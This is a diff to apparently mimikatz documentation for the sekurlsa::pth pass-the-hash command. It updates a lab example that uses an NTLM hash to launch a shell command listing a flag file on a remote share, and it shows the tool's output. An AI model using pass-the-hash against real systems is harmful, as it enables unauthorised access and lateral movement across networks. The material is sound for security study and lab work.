@@ -76,15 +76,16 @@ For this, it starts a process with a fake identity, then replaces fake informati
 * `/run` - _optional_ - the command line to run - default is: `cmd` to have a shell.
 
 ```
-mimikatz # sekurlsa::pth /user:utilisateur /domain:chocolate /ntlm:8e3a18d453ec2450c321003772d678d5 /run:"cmd /k dir \\win81.chocolate.local\test\flag.txt"
+mimikatz # sekurlsa::pth /user:utilisateur /domain:chocolate.local /ntlm:8e3a18d453ec2450c321003772d678d5 /run:"cmd /k dir \\win81.chocolate.local\test\flag.txt"
 user    : utilisateur
-domain  : chocolate
+domain  : chocolate.local
 NTLM    : 8e3a18d453ec2450c321003772d678d5
 Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
-  |  PID  1828
-  |  TID  856
-  |  LUID 0 ; 3201168 (00000000:0030d890)
-  \_ Data copy @ 00000000004A6300 : OK !
+  |  PID  1944
+  |  TID  1952
+  |  LUID 0 ; 1279102 (00000000:0013847e)
+  \_ Data copy MSV1_0   @ 00000000002708A0 : OK !
+  \_ Data copy Kerberos @ 00000000002D1F78 (7 hash) : 18->23 17->23 23 -133 -128 24 -135 OK!
 ```
 **Remarks:**
 * This command does not work with minidumps (nonsense);
